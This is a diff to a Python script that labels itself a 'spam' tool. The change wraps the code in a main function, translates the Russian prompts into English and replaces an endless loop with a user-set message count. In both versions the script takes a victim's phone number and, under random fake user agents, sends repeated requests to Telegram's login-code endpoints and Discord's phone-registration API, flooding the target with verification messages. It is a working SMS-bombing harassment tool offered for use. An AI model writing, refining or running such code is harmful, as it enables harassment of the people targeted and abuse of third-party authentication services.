@@ -6,8 +6,8 @@ import subprocess
 import os 
 
 os.system('cls' if os.name == 'nt' else 'clear')
-
-banner = """
+def main():
+    banner = """
 
 ████████╗░█████╗░██╗░░░██╗██╗░░░░░░█████╗░██████╗░
 ╚══██╔══╝██╔══██╗╚██╗░██╔╝██║░░░░░██╔══██╗██╔══██╗
@@ -25,45 +25,41 @@ banner = """
 
     ╔══════════════════════════════════╗
     ║##################################║
-    ║#                                #║
-    ║#           [1] спам             #║
-    ║#                                #║
-    ║#          [99] выход            #║
-    ║#                                #║
-    ║###############KIT################║
+    ║            [1] spam              ║
+    ║                                  ║
+    ║           [99] exit              ║
+    ║##################################║
     ╚══════════════════════════════════╝
 """
-print(Colorate.Vertical(Colors.blue_to_red, banner))
-choice = input(Colorate.Horizontal(Colors.green_to_blue,'выбирай'))
+    print(Colorate.Vertical(Colors.blue_to_red, banner))
+    choice = input(Colorate.Horizontal(Colors.green_to_blue,'choose: '))
 
-if choice == "1":
-    user = fake_useragent.UserAgent().random
-    headers = {'user_agent' : user}
-    number = int(input(Colorate.Horizontal(Colors.green_to_blue,'Введите номер телефона ->  ')))
-    count = 0
-    nomer = number
-    support = input(Colorate.Horizontal(Colors.green_to_blue,'Нажмите ENTER '))
-    time.sleep(15)
-    print(Colorate.Horizontal(Colors.green_to_blue,'\nготово'))    
-    print(Colorate.Horizontal(Colors.green_to_blue,'Нажмите ENTER для выхода'))
+    if choice == "1":
+        user = fake_useragent.UserAgent().random
+        headers = {'user_agent' : user}
+        number = int(input(Colorate.Horizontal(Colors.green_to_blue,'enter phone number -> ')))
+        count = 0
+        clv = int(input(Colorate.Horizontal(Colors.green_to_blue,'how many msg: ')))
+        time.sleep(1)
 
-    try:
-      while True:
-        response = requests.post('https://my.telegram.org/auth/send_password', headers=headers, data={'phone' : number})
-        response1 = requests.get('https://telegram.org/support?setln=ru', headers=headers)
-        response2 = requests.post('https://my.telegram.org/auth/', headers=headers, data={'phone' : number})
-        response3 = requests.post('https://my.telegram.org/auth/send_password', headers=headers, data={'phone' : number})
-        response4 = requests.get('https://telegram.org/support?setln=ru', headers=headers)
-        response5 = requests.post('https://my.telegram.org/auth/', headers=headers, data={'phone' : number})
-        response6 = requests.post('https://discord.com/api/v9/auth/register/phone',headers=headers, data={"phone": number})
-        print(number)
-        count += 1
-        print("Отправлено", {count})
-    except Exception as e:
-        print(Colorate.Horizontal(Colors.red_to_yellow,'Ошибка'))
+        try:
+          while count < clv:
+            requests.post('https://my.telegram.org/auth/send_password', headers=headers, data={'phone' : number})
+            requests.get('https://telegram.org/support?setln=ru', headers=headers)
+            requests.post('https://my.telegram.org/auth/', headers=headers, data={'phone' : number})
+            requests.post('https://my.telegram.org/auth/send_password', headers=headers, data={'phone' : number})
+            requests.get('https://telegram.org/support?setln=ru', headers=headers)
+            requests.post('https://my.telegram.org/auth/', headers=headers, data={'phone' : number})
+            requests.post('https://discord.com/api/v9/auth/register/phone',headers=headers, data={"phone": number})
+            count += 1
+            print(Colorate.Horizontal(Colors.green_to_blue,'sended'))
+        except Exception as e:
+            print(Colorate.Horizontal(Colors.red_to_yellow,'Error',e))
 
-elif choice == "99":
-    subprocess.run(['python','main.py'])
+    elif choice == "99":
+        subprocess.run(['python','main.py'])
 
-else:
-   exit()
+    else:
+       exit()
+if __name__ == "__main__":
+    main()
